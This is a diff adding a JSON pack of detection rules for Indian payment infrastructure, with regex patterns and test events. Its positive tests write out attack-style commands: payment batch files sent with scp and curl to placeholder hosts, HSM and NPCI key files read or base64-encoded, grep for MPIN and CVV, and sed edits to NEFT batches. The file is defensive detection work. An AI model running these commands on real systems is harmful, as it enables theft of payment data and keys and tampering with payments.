@@ -1,0 +1,632 @@
+{
+ "pack": "fin-in",
+ "rules": [
+  {
+   "id": "fin-in-payment-file-archive",
+   "name": "Payment rail files being archived",
+   "description": "A tool packs files whose names mention NEFT, RTGS, IMPS, UPI or NACH. Batch and settlement jobs can do this; check the account and destination.",
+   "tactic": "Collection",
+   "technique": "T1560.001",
+   "technique_name": "Archive Collected Data: Archive via Utility",
+   "severity": "medium",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(^|/)(tar|zip|7z|7za|rar)\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(?i)(^|[^a-z])(neft|rtgs|imps|upi|nach)([^a-z]|$)"
+     }
+    ]
+   },
+   "tags": [
+    "finance",
+    "india",
+    "neft",
+    "rtgs",
+    "upi"
+   ],
+   "batch": "fin-in-1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/tar",
+      "command": "tar czf /tmp/x.tgz /data/neft/outward/"
+     },
+     {
+      "executable": "/usr/bin/zip",
+      "command": "zip -r /dev/shm/a.zip UPI_settlement_2026.csv"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/tar",
+      "command": "tar czf /tmp/logs.tgz /var/log/nginx"
+     },
+     {
+      "executable": "/usr/bin/zip",
+      "command": "zip -r supimpose.zip /srv/sample"
+     }
+    ]
+   }
+  },
+  {
+   "id": "fin-in-payment-file-transfer",
+   "name": "Payment rail files copied to a remote host",
+   "description": "A transfer tool sends files whose names mention a payment rail to another machine. Scheduled bank interfaces do this too; check the destination.",
+   "tactic": "Exfiltration",
+   "technique": "T1048",
+   "technique_name": "Exfiltration Over Alternative Protocol",
+   "severity": "high",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(^|/)(scp|sftp|rsync|curl|rclone)\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(?i)(^|[^a-z])(neft|rtgs|imps|upi|nach)([^a-z]|$)"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(@[\\w.-]+:|\\s(sftp|ftp|https?)://|\\s-T\\s|\\s--upload-file\\s|\\srclone\\s|^rclone\\s+(copy|sync|move)\\s)"
+     }
+    ]
+   },
+   "tags": [
+    "finance",
+    "india"
+   ],
+   "batch": "fin-in-1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/scp",
+      "command": "scp /data/rtgs/out/batch.txt user@203.0.113.9:/tmp/"
+     },
+     {
+      "executable": "/usr/bin/curl",
+      "command": "curl -T imps_recon.csv https://files.example.net/u"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/scp",
+      "command": "scp /var/log/app.log ops@10.0.0.4:/tmp/"
+     },
+     {
+      "executable": "/usr/bin/rsync",
+      "command": "rsync -a /data/neft/ /backup/neft/"
+     }
+    ]
+   }
+  },
+  {
+   "id": "fin-in-payment-file-inplace-edit",
+   "name": "Payment batch file edited in place",
+   "description": "A stream editor rewrites a NEFT, RTGS, IMPS or NACH batch file in place. A change outside the core banking system deserves a check against the source record.",
+   "tactic": "Impact",
+   "technique": "T1565.001",
+   "technique_name": "Data Manipulation: Stored Data Manipulation",
+   "severity": "high",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(^|/)(sed\\s+(\\S+\\s+)*-i|perl\\s+(\\S+\\s+)*-p?i)"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(?i)(neft|rtgs|imps|nach)[\\w./-]*\\.(txt|csv|dat|xml|req)(\\s|$)"
+     }
+    ]
+   },
+   "tags": [
+    "finance",
+    "india"
+   ],
+   "batch": "fin-in-1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/sed",
+      "command": "sed -i s/000123/000999/ /data/neft/out/NEFT_batch_01.txt"
+     },
+     {
+      "executable": "/usr/bin/perl",
+      "command": "perl -pi -e s/a/b/ rtgs_outward.xml"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/sed",
+      "command": "sed -i s/a/b/ /etc/nginx/nginx.conf"
+     },
+     {
+      "executable": "/usr/bin/sed",
+      "command": "sed -n 1p /data/neft/NEFT_batch_01.txt"
+     }
+    ]
+   }
+  },
+  {
+   "id": "fin-in-upi-vpa-harvest",
+   "name": "Search for UPI IDs in files",
+   "description": "A text search looks for UPI virtual payment addresses (name@bank handles).",
+   "tactic": "Collection",
+   "technique": "T1005",
+   "technique_name": "Data from Local System",
+   "severity": "medium",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(^|/)(grep|egrep|zgrep|rg|awk|findstr)\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(?i)@\\(?(upi|ybl|ibl|axl|paytm|ptyes|apl|oksbi|okaxis|okicici|okhdfcbank)([^a-z.]|$)"
+     }
+    ]
+   },
+   "tags": [
+    "finance",
+    "india",
+    "upi"
+   ],
+   "batch": "fin-in-1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/grep",
+      "command": "grep -rhoE [a-z0-9.]+@(ybl|oksbi|okaxis) /var/log/app"
+     },
+     {
+      "executable": "/usr/bin/zgrep",
+      "command": "zgrep @paytm /srv/logs/txn.log.gz"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/grep",
+      "command": "grep -r admin@upi.example.com /etc"
+     },
+     {
+      "executable": "/usr/bin/grep",
+      "command": "grep -r error /var/log/upi"
+     }
+    ]
+   }
+  },
+  {
+   "id": "fin-in-sensitive-auth-data-search",
+   "name": "Search for UPI PIN, MPIN, CVV or OTP in files",
+   "description": "A recursive search looks for authentication data that payment systems should not keep in logs.",
+   "tactic": "Credential Access",
+   "technique": "T1552.001",
+   "technique_name": "Unsecured Credentials: Credentials In Files",
+   "severity": "high",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(^|/)(grep|egrep|zgrep|rg|findstr)\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(?i)(^|[^a-z])(upi[_ -]?pin|mpin|cvv2?|otp)([^a-z]|$)"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(\\s-\\w*[rR]\\w*\\s|\\s--recursive|(^|/)(zgrep|rg|findstr)\\s|/logs?/)"
+     }
+    ]
+   },
+   "tags": [
+    "finance",
+    "india",
+    "upi"
+   ],
+   "batch": "fin-in-1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/grep",
+      "command": "grep -ri mpin /var/log/psp"
+     },
+     {
+      "executable": "/usr/bin/rg",
+      "command": "rg cvv /opt/switch/logs"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/grep",
+      "command": "grep -r option /etc"
+     },
+     {
+      "executable": "/usr/bin/grep",
+      "command": "grep -c otp notes.md"
+     }
+    ]
+   }
+  },
+  {
+   "id": "fin-in-ifsc-account-harvest",
+   "name": "Search for IFSC codes with account data",
+   "description": "A search uses the IFSC code shape (four letters, a zero, six characters) to pull bank details out of files.",
+   "tactic": "Collection",
+   "technique": "T1005",
+   "technique_name": "Data from Local System",
+   "severity": "medium",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(^|/)(grep|egrep|zgrep|rg|awk|findstr)\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "\\[A-Z\\](\\{4\\}|\\[A-Z\\]\\[A-Z\\]\\[A-Z\\])0\\[(A-Z0-9|0-9A-Z)\\](\\{6\\})?"
+     }
+    ]
+   },
+   "tags": [
+    "finance",
+    "india"
+   ],
+   "batch": "fin-in-1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/grep",
+      "command": "grep -rEo [A-Z]{4}0[A-Z0-9]{6} /home"
+     },
+     {
+      "executable": "/usr/bin/awk",
+      "command": "awk /[A-Z]{4}0[0-9A-Z]{6}/ dump.txt"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/grep",
+      "command": "grep -r IFSC /opt/app/src"
+     },
+     {
+      "executable": "/usr/bin/grep",
+      "command": "grep -E [A-Z]{5}[0-9]{4}[A-Z] form.txt"
+     }
+    ]
+   }
+  },
+  {
+   "id": "fin-in-payment-table-dump",
+   "name": "Database dump of payment transaction tables",
+   "description": "A database export names UPI, NEFT, RTGS, IMPS or NACH tables. Backup jobs can do this; check who ran it and where the output went.",
+   "tactic": "Collection",
+   "technique": "T1005",
+   "technique_name": "Data from Local System",
+   "severity": "medium",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(^|/)(mysqldump|pg_dump|expdp|exp|mongodump|bcp)\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(?i)(upi|neft|rtgs|imps|nach)_?(txn|transaction|payment|mandate|settlement|benef)"
+     }
+    ]
+   },
+   "tags": [
+    "finance",
+    "india"
+   ],
+   "batch": "fin-in-1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/pg_dump",
+      "command": "pg_dump -t upi_transactions switchdb"
+     },
+     {
+      "executable": "/usr/bin/mysqldump",
+      "command": "mysqldump core neft_payment"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/pg_dump",
+      "command": "pg_dump -t users appdb"
+     },
+     {
+      "executable": "/usr/bin/mysqldump",
+      "command": "mysqldump imps"
+     }
+    ]
+   }
+  },
+  {
+   "id": "fin-in-hsm-key-file-access",
+   "name": "Payment HSM key file read or copied",
+   "description": "A command reads or copies a file named like an HSM key block (LMK, ZMK, ZPK). Payment HSM keys are not meant to be handled as ordinary files.",
+   "tactic": "Credential Access",
+   "technique": "T1552.004",
+   "technique_name": "Unsecured Credentials: Private Keys",
+   "severity": "critical",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(^|/)(cat|cp|scp|xxd|base64|strings|od|tar|zip)\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(?i)(^|[\\s/_.-])(lmk|zmk|zpk)([_.-][\\w-]*)?\\.(key|bin|dat|txt|enc)(\\s|$)"
+     }
+    ]
+   },
+   "tags": [
+    "finance",
+    "india"
+   ],
+   "batch": "fin-in-1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/cat",
+      "command": "cat /opt/hsm/lmk.key"
+     },
+     {
+      "executable": "/usr/bin/cp",
+      "command": "cp zpk_prod.bin /tmp/"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/cat",
+      "command": "cat /etc/ssl/private/server.key"
+     },
+     {
+      "executable": "/usr/bin/cat",
+      "command": "cat lmk-notes.md"
+     }
+    ]
+   }
+  },
+  {
+   "id": "fin-in-upi-psp-key-access",
+   "name": "UPI or NPCI key or certificate file read or copied",
+   "description": "A command reads or copies a private key or keystore named for UPI, NPCI or a PSP integration.",
+   "tactic": "Credential Access",
+   "technique": "T1552.004",
+   "technique_name": "Unsecured Credentials: Private Keys",
+   "severity": "high",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(^|/)(cat|cp|scp|base64|xxd|strings|tar|zip)\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(?i)(npci|upi|psp)[\\w.-]*\\.(p12|pfx|jks|key|pem)(\\s|$)"
+     }
+    ]
+   },
+   "tags": [
+    "finance",
+    "india",
+    "upi"
+   ],
+   "batch": "fin-in-1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/base64",
+      "command": "base64 /etc/psp/npci_signing.p12"
+     },
+     {
+      "executable": "/usr/bin/cp",
+      "command": "cp upi-private.pem /dev/shm/"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/cat",
+      "command": "cat /etc/ssl/certs/ca.pem"
+     },
+     {
+      "executable": "/usr/bin/cat",
+      "command": "cat npci_circular.pdf"
+     }
+    ]
+   }
+  },
+  {
+   "id": "fin-in-lookalike-payment-domain",
+   "name": "Lookup of a look-alike of NPCI, BHIM, UPI or RBI",
+   "description": "A DNS query joins a payment brand or the central bank with a lure word (KYC, refund, reward, verify). The official npci.org.in, bhimupi.org.in and rbi.org.in names are left out.",
+   "tactic": "Initial Access",
+   "technique": "T1566.002",
+   "technique_name": "Phishing: Spearphishing Link",
+   "severity": "medium",
+   "os": "linux",
+   "event_type": "dns",
+   "match": {
+    "all": [
+     {
+      "field": "query",
+      "op": "regex",
+      "pattern": "(?i)(^|[.-])(npci|bhim|bhimupi|upi|rbi)[.-]?(kyc|refund|reward|cashback|verify|verification|update|unblock)([.-]|$)"
+     },
+     {
+      "not": {
+       "field": "query",
+       "op": "regex",
+       "pattern": "(?i)(^|\\.)(npci\\.org\\.in|bhimupi\\.org\\.in|rbi\\.org\\.in)\\.?$"
+      }
+     }
+    ]
+   },
+   "tags": [
+    "finance",
+    "india",
+    "upi"
+   ],
+   "batch": "fin-in-1",
+   "tests": {
+    "positive": [
+     {
+      "attrs": {
+       "query": "upi-refund.example.top",
+       "qtype": "A"
+      }
+     },
+     {
+      "attrs": {
+       "query": "login.rbikyc.example.com",
+       "qtype": "A"
+      }
+     }
+    ],
+    "negative": [
+     {
+      "attrs": {
+       "query": "www.npci.org.in",
+       "qtype": "A"
+      }
+     },
+     {
+      "attrs": {
+       "query": "rbi.org.in",
+       "qtype": "A"
+      }
+     },
+     {
+      "attrs": {
+       "query": "upi.example.com",
+       "qtype": "A"
+      }
+     }
+    ]
+   }
+  },
+  {
+   "id": "fin-in-lookalike-bank-domain",
+   "name": "Lookup of a look-alike of an Indian bank",
+   "description": "A DNS query joins a large Indian bank name with a lure word. Names under .bank.in, which RBI reserved for banks, are left out.",
+   "tactic": "Initial Access",
+   "technique": "T1566.002",
+   "technique_name": "Phishing: Spearphishing Link",
+   "severity": "medium",
+   "os": "linux",
+   "event_type": "dns",
+   "match": {
+    "all": [
+     {
+      "field": "query",
+      "op": "regex",
+      "pattern": "(?i)(^|[.-])(sbi|onlinesbi|hdfc|hdfcbank|icici|icicibank|axisbank|pnb|kotak|canara|bankofbaroda)[.-]?(kyc|netbanking|reward|rewards|refund|verify|verification|update|unblock|pancard)([.-]|$)"
+     },
+     {
+      "not": {
+       "field": "query",
+       "op": "regex",
+       "pattern": "(?i)\\.(bank\\.in|hdfcbank\\.com|icicibank\\.com|axisbank\\.com|onlinesbi\\.sbi|sbi\\.co\\.in|pnbindia\\.in)\\.?$"
+      }
+     }
+    ]
+   },
+   "tags": [
+    "finance",
+    "india"
+   ],
+   "batch": "fin-in-1",
+   "tests": {
+    "positive": [
+     {
+      "attrs": {
+       "query": "sbi-kyc.example.xyz",
+       "qtype": "A"
+      }
+     },
+     {
+      "attrs": {
+       "query": "secure.hdfcbank-verify.example.com",
+       "qtype": "A"
+      }
+     }
+    ],
+    "negative": [
+     {
+      "attrs": {
+       "query": "netbanking.hdfc.bank.in",
+       "qtype": "A"
+      }
+     },
+     {
+      "attrs": {
+       "query": "onlinesbi.sbi",
+       "qtype": "A"
+      }
+     },
+     {
+      "attrs": {
+       "query": "www.icicibank.com",
+       "qtype": "A"
+      }
+     },
+     {
+      "attrs": {
+       "query": "kyc.example.com",
+       "qtype": "A"
+      }
+     }
+    ]
+   }
+  }
+ ]
+}
